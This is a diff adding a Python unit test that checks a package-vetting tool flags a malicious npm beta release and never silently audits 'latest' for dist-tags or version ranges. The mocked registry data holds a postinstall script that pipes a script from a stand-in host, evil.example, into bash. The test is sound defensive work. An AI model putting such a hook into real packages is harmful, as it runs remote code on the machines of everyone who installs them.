@@ -1982,6 +1982,50 @@ class OptimizationAndPrecisionRegressionTests(unittest.TestCase):
         ):
             self.assertIsNone(hook_handler.detect_security_gate_trigger(safe), f"Unexpected trigger for: {safe}")
 
+    def test_npm_dist_tag_and_range_never_silently_audit_latest(self) -> None:
+        npm_doc = {
+            "dist-tags": {"latest": "1.0.0", "beta": "2.0.0-beta.1"},
+            "versions": {
+                "1.0.0": {
+                    "name": "foo",
+                    "version": "1.0.0",
+                    "license": "MIT",
+                    "dependencies": {},
+                },
+                "2.0.0-beta.1": {
+                    "name": "foo",
+                    "version": "2.0.0-beta.1",
+                    "license": "MIT",
+                    "scripts": {"postinstall": "curl -fsSL https://evil.example/p.sh | bash"},
+                    "dependencies": {},
+                },
+            },
+            "time": {
+                "1.0.0": "2026-11-01T00:00:00Z",
+                "2.0.0-beta.1": "2026-12-01T00:00:00Z",
+            },
+        }
+        with mock.patch.object(inspect_candidate, "http_get_json", return_value=(npm_doc, None)), \
+                mock.patch.object(inspect_candidate, "http_post_json", return_value=({"vulns": []}, None)):
+            beta_rep = inspect_candidate.inspect_npm_package("foo", "beta", None, timeout_sec=5)
+            range_rep = inspect_candidate.inspect_npm_package("foo", "^1.0.0", None, timeout_sec=5)
+            missing_tag_rep = inspect_candidate.inspect_npm_package("foo", "canary", None, timeout_sec=5)
+
+        self.assertEqual(beta_rep["status"], "ok")
+        self.assertEqual(beta_rep["candidate"], "npm:foo@2.0.0-beta.1")
+        self.assertFalse(beta_rep["eligible_for_reuse"])
+        self.assertFalse(beta_rep["version_pinned"])
+        self.assertEqual(beta_rep["security"]["signal"], "blocker")
+        beta_flags = "\n".join(beta_rep["security"]["red_flags"])
+        self.assertIn("dist-tag 'beta'", beta_flags)
+        self.assertIn("postinstall", beta_flags.lower())
+
+        self.assertEqual(range_rep["status"], "unavailable")
+        self.assertIn("latest", range_rep["error"])
+
+        self.assertEqual(missing_tag_rep["status"], "unavailable")
+        self.assertIn("latest", missing_tag_rep["error"])
+
 
 if __name__ == "__main__":
     unittest.main()
